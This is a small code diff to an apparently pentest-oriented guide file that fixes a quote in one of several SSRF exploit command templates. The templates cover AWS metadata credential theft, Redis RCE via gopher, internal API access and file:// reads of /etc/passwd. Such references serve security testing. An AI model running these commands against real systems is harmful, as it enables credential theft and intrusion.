@@ -214,7 +214,7 @@ const GUIDES = {
     exploit: [
       { t: 'AWS Metadata Credential Theft', b: 'Steal IAM credentials via IMDS.', cmd: `curl "[TARGET_URL]?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/"\ncurl "[TARGET_URL]?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/[ROLE_NAME]"` },
       { t: 'Redis RCE via Gopher',    b: 'Use gopher:// to write to Redis and achieve RCE.', cmd: `python2 gopherus.py --exploit redis\n# Use generated gopher:// URL in the SSRF parameter` },
-      { t: 'Internal API Abuse',      b: 'Access internal APIs not exposed to internet.', cmd: `curl "[TARGET_URL]?url=http://192.168.1.1/admin/\ncurl "[TARGET_URL]?url=http://localhost:8500/v1/agent/members"` },
+      { t: 'Internal API Abuse',      b: 'Access internal APIs not exposed to internet.', cmd: `curl "[TARGET_URL]?url=http://192.168.1.1/admin/"\ncurl "[TARGET_URL]?url=http://localhost:8500/v1/agent/members"` },
       { t: 'File Read via file://',   b: 'If file:// is allowed, read local files.', cmd: `curl "[TARGET_URL]?url=file:///etc/passwd"` },
     ],
     mitigate: [
